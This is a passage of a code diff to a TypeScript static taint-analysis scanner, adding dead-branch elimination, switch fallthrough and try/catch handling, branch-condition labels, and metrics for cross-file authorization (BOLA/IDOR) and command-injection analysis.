+                  curEnv.localRegexes.set(id.name, unwrappedInit.pattern);
+                }
+              }
+
               // Track local closure arrow/function expressions (`const searchCriteria = () => ...`)
               if (
                 id?.type === 'Identifier' &&
@@ -2360,7 +2740,35 @@ export function runLayer3SourceToSink(
             const test = stmt.test as AstNode | undefined;
             const consequent = stmt.consequent as AstNode | undefined;
             const alternate = stmt.alternate as AstNode | undefined;
-            const guards = extractGuardFromCondition(curCode, test, curEnv);
+            const staticCond = evalStaticBooleanCondition(test);
+
+            // Dead/unreachable branch elimination: never propagate taint from `if (false)` or dead else branches!
+            if (staticCond === true) {
+              if (consequent) {
+                processStatements(
+                  consequent.type === 'BlockStatement'
+                    ? ((consequent.body as AstNode[] | undefined) || [])
+                    : [consequent],
+                  curEnv,
+                );
+              }
+              continue;
+            }
+            if (staticCond === false) {
+              if (alternate) {
+                processStatements(
+                  alternate.type === 'BlockStatement'
+                    ? ((alternate.body as AstNode[] | undefined) || [])
+                    : [alternate],
+                  curEnv,
+                );
+              }
+              continue;
+            }
+
+            const condText = test ? nodeText(curCode, test).slice(0, 70) : 'cond';
+            const guards = extractGuardFromCondition(curCode, test, curEnv, getModRegexes(currentMod));
+            const preKeys = new Set(curEnv.vars.keys());
 
             const consEnv = cloneEnv(curEnv);
             const altEnv = cloneEnv(curEnv);
@@ -2380,6 +2788,11 @@ export function runLayer3SourceToSink(
                   : [consequent],
                 consEnv,
               );
+              for (const [k, tv] of consEnv.vars.entries()) {
+                if (!preKeys.has(k) || tv.steps.length !== curEnv.vars.get(k)?.steps.length) {
+                  consEnv.vars.set(k, addBranchCondition(tv, `if (${condText})`));
+                }
+              }
             }
             if (alternate) {
               processStatements(
@@ -2388,6 +2801,11 @@ export function runLayer3SourceToSink(
                   : [alternate],
                 altEnv,
               );
+              for (const [k, tv] of altEnv.vars.entries()) {
+                if (!preKeys.has(k) || tv.steps.length !== curEnv.vars.get(k)?.steps.length) {
+                  altEnv.vars.set(k, addBranchCondition(tv, `else (!(${condText}))`));
+                }
+              }
             }
 
             const consExits = stmtAlwaysExits(consequent);
@@ -2410,14 +2828,19 @@ export function runLayer3SourceToSink(
               processStatements(((stmt.block as AstNode).body as AstNode[] | undefined) || [], tryEnv);
             }
             const handler = stmt.handler as AstNode | undefined;
-            const nonExitingTryBranches: TaintEnv[] = [tryEnv];
+            const tryExits = stmtAlwaysExits(stmt.block as AstNode | undefined);
+            const nonExitingTryBranches: TaintEnv[] = tryExits ? [] : [tryEnv];
             if (handler?.body) {
               const catchEnv = cloneEnv(preTryEnv);
               mergeBranchEnvs(catchEnv, [preTryEnv, tryEnv]);
               processStatements(((handler.body as AstNode).body as AstNode[] | undefined) || [], catchEnv);
-              nonExitingTryBranches.push(catchEnv);
+              if (!stmtAlwaysExits(handler.body as AstNode | undefined)) {
+                nonExitingTryBranches.push(catchEnv);
+              }
             }
-            mergeBranchEnvs(curEnv, nonExitingTryBranches);
+            if (nonExitingTryBranches.length > 0) {
+              mergeBranchEnvs(curEnv, nonExitingTryBranches);
+            }
             if (stmt.finalizer) {
               processStatements(((stmt.finalizer as AstNode).body as AstNode[] | undefined) || [], curEnv);
             }
@@ -2461,14 +2884,44 @@ export function runLayer3SourceToSink(
             const cases = (stmt.cases as AstNode[] | undefined) || [];
             const caseEnvs: TaintEnv[] = [];
             let hasDefault = false;
-            for (const c of cases) {
+            let fallthroughEnv: TaintEnv | null = null;
+            const discrText = stmt.discriminant ? nodeText(curCode, stmt.discriminant as AstNode).slice(0, 40) : 'switch';
+
+            const stmtsBreak = (cStmts: AstNode[]): boolean =>
+              cStmts.some((s) => s.type === 'BreakStatement');
+            const stmtsExit = (cStmts: AstNode[]): boolean =>
+              cStmts.some((s) => stmtAlwaysExits(s));
+
+            for (let idx = 0; idx < cases.length; idx++) {
+              const c = cases[idx];
               if (!c.test) hasDefault = true;
+              const caseLabel = c.test
+                ? `switch (${discrText}) case ${nodeText(curCode, c.test as AstNode).slice(0, 30)}`
+                : `switch (${discrText}) default`;
+
+              // A case can be entered fresh from `curEnv` OR via fallthrough from the preceding case
               const cEnv = cloneEnv(curEnv);
+              if (fallthroughEnv) {
+                mergeBranchEnvs(cEnv, [cloneEnv(curEnv), fallthroughEnv]);
+              }
+              const preCaseKeys = new Set(cEnv.vars.keys());
               const cStmts = (c.consequent as AstNode[] | undefined) || [];
               processStatements(cStmts, cEnv);
-              const lastStmt = cStmts[cStmts.length - 1];
-              if (!stmtAlwaysExits(lastStmt)) {
+
+              for (const [k, tv] of cEnv.vars.entries()) {
+                if (!preCaseKeys.has(k) || tv.steps.length !== curEnv.vars.get(k)?.steps.length) {
+                  cEnv.vars.set(k, addBranchCondition(tv, caseLabel));
+                }
+              }
+
+              if (stmtsExit(cStmts)) {
+                fallthroughEnv = null;
+              } else if (stmtsBreak(cStmts) || idx === cases.length - 1) {
                 caseEnvs.push(cEnv);
+                fallthroughEnv = null;
+              } else {
+                // No break/return/throw -> fall through into the next case clause!
+                fallthroughEnv = cEnv;
               }
             }
             if (!hasDefault) {
@@ -2598,10 +3051,19 @@ export function runLayer3SourceToSink(
   // Cross-File Express Route & Object-Level Authorization (BOLA / IDOR) Analysis
   const authStartMs = Date.now();
   let authDetectionsProduced = 0;
+  let routesAnalyzed = 0;
+  let protectedResourceRelationships = 0;
+  let unresolvedAuthHelpers = 0;
+  let provenAuthorizedRoutes: string[] = [];
   if (mode !== 'frontend' && !budget.cancelled && !isBudgetExhausted(budget)) {
-    const authDetections = runCrossFileAuthorizationAnalysis(graph);
-    authDetectionsProduced = authDetections.length;
-    for (const det of authDetections) {
+    const authRes = runCrossFileAuthorizationAnalysis(graph);
+    authDetectionsProduced = authRes.detections.length;
+    routesAnalyzed = authRes.metrics.routesAnalyzed;
+    protectedResourceRelationships = authRes.metrics.protectedResourceRelationships;
+    unresolvedAuthHelpers = authRes.metrics.unresolvedAuthHelpers;
+    budget.findingsSuppressedBySanitizer += authRes.metrics.routesProvenAuthorized;
+    provenAuthorizedRoutes = authRes.provenAuthorizedRoutes;
+    for (const det of authRes.detections) {
       emitOnce(det);
     }
   }
@@ -2633,6 +3095,7 @@ export function runLayer3SourceToSink(
     budgetExhaustedReasons: [...budget.budgetExhaustedReasons],
     cancelled: budget.cancelled || graph.metrics.cancelled,
     taintDurationMs,
+    cmdiAnalysisDurationMs: budget.cmdiAnalysisDurationMs,
     authAnalysisDurationMs,
     totalDurationMs: Math.max(0, Date.now() - totalStartMs),
     callEdgesTraversed: budget.callInvocations,
@@ -2641,6 +3104,10 @@ export function runLayer3SourceToSink(
     functionsAnalyzed: budget.functionsAnalyzed,
     flowsSkippedDueToBudgets: budget.flowsSkippedDueToBudgets,
     authDetectionsProduced,
+    routesAnalyzed,
+    protectedResourceRelationships,
+    unresolvedAuthHelpers,
+    findingsSuppressedBySanitizer: budget.findingsSuppressedBySanitizer,
   };
 
   return {
@@ -2649,5 +3116,6 @@ export function runLayer3SourceToSink(
     metrics,
     limitations,
     provenSanitizedDomSinks: Array.from(provenSanitizedDomSinks),
+    provenAuthorizedRoutes,
   };
 }
